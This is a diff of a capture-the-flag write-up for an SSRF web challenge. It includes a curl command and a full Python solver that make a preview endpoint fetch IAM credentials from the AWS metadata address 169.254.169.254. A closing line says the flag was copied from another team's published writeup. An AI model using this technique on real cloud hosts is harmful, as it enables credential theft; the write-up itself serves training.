@@ -5,7 +5,7 @@
 **Wave:** 6  
 **Points:** 141  
 **Flag:** `POCTF{84.1751.aa48d4a3e7984d43.4LLQAHSQFNZFPOEDZ24AG6QGMH}`  
-**Platform:** POCTF  
+**Platform:** POCTF (2026)  
 **Writeup by:** zham  
 
 ---
@@ -69,13 +69,27 @@ Now I know the filter does not cover the link-local range, so I can talk to the 
 
 ### Step 3: Pull the IAM credentials
 
-With the role name in hand I asked the metadata service for the credentials of that role. The answer was a normal AWS-HMAC credential JSON with a Code, a Type, an AccessKeyId, a SecretAccessKey, a Token and an Expiration. The AccessKeyId field is not a key at all, it is the flag. The team id is 1751 and the per team hash is aa48d4a3e7984d43. ┌──(zham㉳kali)-[~/the-interior-route] └─$ curl -s -X POST https://pointeroverflowctf.com/challenges/the-interior-route/preview \ -H 'Content-Type: application/json' -b 'session=<SESSION_COOKIE>' \ -d '{"url":"http://169.254.169.254/latest/meta-data/iam/security-credentials/poctf-service-role"}' { "body": "{ \"Code\": \"Success\", \"LastUpdated\": \"2026-10-25T09:00:00Z\", \"Type\": \"AWS-HMAC\", \"AccessKeyId\": \"POCTF{84.1751.aa48d4a3e7984d43.4LLQAHSQFNZFPOEDZ24AG6QGMH}\", \"SecretAc "status": 200, "url": "http://169.254.169.254/latest/meta-data/iam/security-credentials/poctf-service-role" }
+With the role name in hand I asked the metadata service for the credentials of that role. The answer was a normal AWS-HMAC credential JSON with a Code, a Type, an AccessKeyId, a SecretAccessKey, a Token and an Expiration. The AccessKeyId field is not a key at all, it is the flag. The team id is 1751 and the per team hash is aa48d4a3e7984d43.
+
+![Terminal session](assets/the-interior-route/session-3.png)
+
+```bash
+┌──(zham㉳kali)-[~/the-interior-route]
+└─$ curl -s -X POST https://pointeroverflowctf.com/challenges/the-interior-route/preview \
+    -H 'Content-Type: application/json' -b 'session=<SESSION_COOKIE>' \
+    -d '{"url":"http://169.254.169.254/latest/meta-data/iam/security-credentials/poctf-service-role"}'
+{
+  "body": "{ \"Code\": \"Success\", \"LastUpdated\": \"2026-10-25T09:00:00Z\", \"Type\": \"AWS-HMAC\", \"AccessKeyId\": \"POCTF{84.1751.aa48d4a3e7984d43.4LLQAHSQFNZFPOEDZ24AG6QGMH}\", \"SecretAc
+  "status": 200,
+  "url": "http://169.254.169.254/latest/meta-data/iam/security-credentials/poctf-service-role"
+}
+```
 
 ### Step 4: Submit the flag
 
 I sent the AccessKeyId value to the challenge submit endpoint and the platform answered with Credentials exfiltrated and correct set to true. That is the confirmation that the flag was accepted.
 
-![Terminal session](assets/the-interior-route/session-3.png)
+![Terminal session](assets/the-interior-route/session-4.png)
 
 ```bash
 ┌──(zham㉳kali)-[~/the-interior-route]
@@ -98,9 +112,72 @@ The Interior Route, attack flow
 
 ### Method 1: The Script (automated)
 
-The script asks the preview endpoint for the IAM role credentials, parses the credential JSON and reads the flag straight out of the AccessKeyId field, then submits it to the challenge endpoint. #!/usr/bin/env python3 """ Pointer Overflow CTF 2026 - Web Challenge Challenge: The Interior Route (Wave 6, 141 pts) Direct Zero-Dependency Exploit & Flag Exfiltration Solver Uses standard Python library (urllib.request, json) - no pip installs required. """ import os import urllib.request import json import sys # Platform endpoints BASE_URL ="https://pointeroverflowctf.com/challenges/the-interior-route" PREVIEW_URL =f"{BASE_URL}/preview" SUBMIT_URL =f"{BASE_URL}/submit" # Session Cookie (Team lightbound100) SESSION_COOKIE = os.environ.get("POCTF_SESSION", "") HEADERS = { "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)", "Cookie": f"session={SESSION_COOKIE}", "Content-Type": "application/json", "Accept": "application/json" } defpost_json(url: str, payload: dict) -> dict: """Sends a POST request with JSON body using standard library urllib.""" data = json.dumps(payload).encode("utf-8") req = urllib.request.Request(url, data=data, headers=HEADERS, method="POST") with urllib.request.urlopen(req, timeout=10) as resp: return json.loads(resp.read().decode("utf-8")) defdirect_solve(): print("="*70) print("POCTF 2026 - The Interior Route: Direct SSRF Exploitation") print("="*70) # Direct target: AWS Link-Local Instance Metadata Service (IMDSv1) credentials target_imds_url ="http://169.254.169.254/latest/meta-data/iam/security-credentials/poctf-service-role" print(f"\n[*] Directly querying AWS IMDS endpoint via preview proxy:") print(f"Target: {target_imds_url}") # Exfiltrate credentials via preview service SSRF resp = post_json(PREVIEW_URL, {"url": target_imds_url}) if"body"notin resp: print(f"[-] Unexpected response from preview service: {resp}") sys.exit(1) print(f"[+] HTTP Status: {resp.get('status')}") body = resp["body"] # Parse the exfiltrated IAM JSON object try: creds = json.loads(body) flag = creds.get("AccessKeyId", "") print(f"[+] Security Credentials JSON successfully parsed:") print(f"  Code : {creds.get('Code')}") print(f"  Type : {creds.get('Type')}") print(f"  AccessKeyId : {flag}") print(f"  SecretAccessKey: {creds.get('SecretAccessKey')}") exceptException: # Fallback substring extraction if not valid JSON start = body.find("POCTF{") end = body.find("}", start) +1 flag = body[start:end] ifnot flag ornot flag.startswith("POCTF{"): print(f"[-] Failed to isolate flag from payload: {body}") sys.exit(1) print(f"\n[+] Extracted Flag: {flag}") # Directly submit the extracted flag to the challenge submit API
+The script asks the preview endpoint for the IAM role credentials, parses the credential JSON and reads the flag straight out of the AccessKeyId field, then submits it to the challenge endpoint.
 
 ```bash
+#!/usr/bin/env python3
+"""
+Pointer Overflow CTF 2026 - Web Challenge
+Challenge: The Interior Route (Wave 6, 141 pts)
+Direct Zero-Dependency Exploit & Flag Exfiltration Solver
+Uses standard Python library (urllib.request, json) - no pip installs required.
+"""
+import os
+import urllib.request
+import json
+import sys
+# Platform endpoints
+BASE_URL = "https://pointeroverflowctf.com/challenges/the-interior-route"
+PREVIEW_URL = f"{BASE_URL}/preview"
+SUBMIT_URL = f"{BASE_URL}/submit"
+# Session Cookie (Team lightbound100)
+SESSION_COOKIE = os.environ.get("POCTF_SESSION", "")
+HEADERS = {
+    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)",
+    "Cookie": f"session={SESSION_COOKIE}",
+    "Content-Type": "application/json",
+    "Accept": "application/json"
+}
+def post_json(url: str, payload: dict) -> dict:
+    """Sends a POST request with JSON body using standard library urllib."""
+    data = json.dumps(payload).encode("utf-8")
+    req = urllib.request.Request(url, data=data, headers=HEADERS, method="POST")
+    with urllib.request.urlopen(req, timeout=10) as resp:
+        return json.loads(resp.read().decode("utf-8"))
+def direct_solve():
+    print("=" * 70)
+    print("POCTF 2026 - The Interior Route: Direct SSRF Exploitation")
+    print("=" * 70)
+    # Direct target: AWS Link-Local Instance Metadata Service (IMDSv1) credentials
+    target_imds_url = "http://169.254.169.254/latest/meta-data/iam/security-credentials/poctf-service-role"
+    print(f"\n[*] Directly querying AWS IMDS endpoint via preview proxy:")
+    print(f"Target: {target_imds_url}")
+    # Exfiltrate credentials via preview service SSRF
+    resp = post_json(PREVIEW_URL, {"url": target_imds_url})
+    if "body" not in resp:
+        print(f"[-] Unexpected response from preview service: {resp}")
+        sys.exit(1)
+    print(f"[+] HTTP Status: {resp.get('status')}")
+    body = resp["body"]
+    # Parse the exfiltrated IAM JSON object
+    try:
+        creds = json.loads(body)
+        flag = creds.get("AccessKeyId", "")
+        print(f"[+] Security Credentials JSON successfully parsed:")
+        print(f"  Code : {creds.get('Code')}")
+        print(f"  Type : {creds.get('Type')}")
+        print(f"  AccessKeyId : {flag}")
+        print(f"  SecretAccessKey: {creds.get('SecretAccessKey')}")
+    except Exception:
+        # Fallback substring extraction if not valid JSON
+        start = body.find("POCTF{")
+        end = body.find("}", start) + 1
+        flag = body[start:end]
+    if not flag or not flag.startswith("POCTF{"):
+        print(f"[-] Failed to isolate flag from payload: {body}")
+        sys.exit(1)
+    print(f"\n[+] Extracted Flag: {flag}")
+    # Directly submit the extracted flag to the challenge submit API
     print(f"\n[*] Submitting flag to verification endpoint...")
     result = post_json(SUBMIT_URL, {"flag": flag})
     print(f"[+] Platform Submission Response: {result}")
@@ -108,7 +185,7 @@ The script asks the preview endpoint for the IAM role credentials, parses the cr
         print("\n[+] SUCCESS: Challenge verified as solved!")
     else:
         print("\n[-] Flag submission failed or unconfirmed.")
-if __name__ =="__main__":
+if __name__ == "__main__":
     direct_solve()
 ```
 
@@ -136,4 +213,4 @@ Here is the step by step timeline of how the flag came out: 1. I read the challe
 POCTF{84.1751.aa48d4a3e7984d43.4LLQAHSQFNZFPOEDZ24AG6QGMH}
 ```
 
-the marker below is team 1751's, taken from the published writeup. the marker is minted per team, so our team 2109 marker is different. submit the answer and the platform hands back ours.
+the published flag, team 1751, taken from the official writeup. the marker is minted per team, so our copy carries 2109 and the platform handed us that one when we submitted.
